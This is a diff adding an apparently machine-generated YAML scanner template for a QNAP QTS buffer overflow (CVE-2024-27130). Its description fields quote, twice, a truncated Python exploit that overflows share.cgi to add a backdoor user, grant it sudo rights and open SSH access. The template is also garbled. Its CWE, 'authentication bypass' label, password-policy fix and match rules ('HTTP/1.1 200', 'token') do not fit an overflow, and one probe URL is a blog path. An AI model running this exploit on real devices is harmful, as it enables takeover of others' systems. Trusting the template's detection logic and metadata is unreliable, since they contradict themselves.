@@ -1,0 +1,121 @@
+Id:
+VulnIde: 'vuln-Tss-5251'
+Name: 'QNAP-QTS溢出导致的未授权RCE漏洞(CVE-2024-27130)'
+CVEId: 'CVE-2024-27130'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/cgi-bin/filemanager/share.cgi'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/qnap-qts-qnapping-at-the-wheel-cve-2024-27130-and-friends/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      login success
+      登录成功
+      admin admin
+      HTTP/1.1 200
+      token
+      session
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】QNAP-QTS溢出导致的未授权RCE漏洞(CVE-2024-27130)
+  
+  【复现要点（语料节选）】
+  %3Ch2%3EQNAP-QTS溢出导致的未授权RCE漏洞(CVE-2024-27130)%3C/h2%3E
+  %3Cp%3Eshare.cgi的No_Support_ACL函数中未修补的堆栈缓冲区溢出漏洞，该漏洞可让攻击者在满足特定先决条件时执行远程代码。%3C/p%3E
+  %3Ch2%3E利用脚本%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eimport argparse
+  import os
+  import requests
+  import urllib3
+  urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+  parser = argparse.ArgumentParser(prog='PoC', description='PoC for CVE-2024-27130', usage="Obtain an 'ssid' by requesting a NAS user to share a file to you.")
+  parser.add_argument('host')
+  parser.add_argument('ssid')
+  def main(args):
+   docmd(args, f"/../../../../usr/local/bin/useradd -p \\"$(openssl passwd -6 {parsedArgs.password})\\" watchtowr #".encode('ascii'))
+   docmd(args, b"/bin/sed -i -e 's/AllowUsers /AllowUsers watchtowr /' /etc/config/ssh/sshd_config # ")
+   docmd(args, b"/../../../../bin/echo watchtowr ALL=\\\\(ALL\\\\) ALL >> /usr/etc/sudoers # ")
+   docmd(args, b"/../../../../usr/bin/killall -SIGHUP sshd # ")
+  def docmd(args, cmd):
+   print(f"Doing command '{cmd}'")
+   buf = cmd
+   buf = buf + b'A' * (4082 - len(buf))
+   buf = buf + (0x54140508).to_bytes(4, 'little') # delimiter
+   buf = buf + (0x54140508).to_bytes(4, 'little') # r0 and r3
+   buf = buf + (0x54140508).to_b
+  
+  【判定依据】响应出现登录/授权成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-8226）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108226
+  https://github.com/watchtowrlabs/CVE-2024-27130
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: QNAP-QTS溢出导致的未授权RCE漏洞(CVE-2024-27130)
+    Description: |
+      【语料描述】QNAP-QTS溢出导致的未授权RCE漏洞(CVE-2024-27130)
+      
+      【复现要点（语料节选）】
+      %3Ch2%3EQNAP-QTS溢出导致的未授权RCE漏洞(CVE-2024-27130)%3C/h2%3E
+      %3Cp%3Eshare.cgi的No_Support_ACL函数中未修补的堆栈缓冲区溢出漏洞，该漏洞可让攻击者在满足特定先决条件时执行远程代码。%3C/p%3E
+      %3Ch2%3E利用脚本%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eimport argparse
+      import os
+      import requests
+      import urllib3
+      urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+      parser = argparse.ArgumentParser(prog='PoC', description='PoC for CVE-2024-27130', usage="Obtain an 'ssid' by requesting a NAS user to share a file to you.")
+      parser.add_argument('host')
+      parser.add_argument('ssid')
+      def main(args):
+       docmd(args, f"/../../../../usr/local/bin/useradd -p \\"$(openssl passwd -6 {parsedArgs.password})\\" watchtowr #".encode('ascii'))
+       docmd(args, b"/bin/sed -i -e 's/AllowUsers /AllowUsers watchtowr /' /etc/config/ssh/sshd_config # ")
+       docmd(args, b"/../../../../bin/echo watchtowr ALL=\\\\(ALL\\\\) ALL >> /usr/etc/sudoers # ")
+       docmd(args, b"/../../../../usr/bin/killall -SIGHUP sshd # ")
+      def docmd(args, cmd):
+       print(f"Doing command '{cmd}'")
+       buf = cmd
+       buf = buf + b'A' * (4082 - len(buf))
+       buf = buf + (0x54140508).to_bytes(4, 'little') # delimiter
+       buf = buf + (0x54140508).to_bytes(4, 'little') # r0 and r3
+       buf = buf + (0x54140508).to_b
+      
+      【判定依据】响应出现登录/授权成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-8226）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-8226)
+    Description: |
+      [Corpus] Authentication Bypass / Unauthorized Access in the component described by the article (aid-8226). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
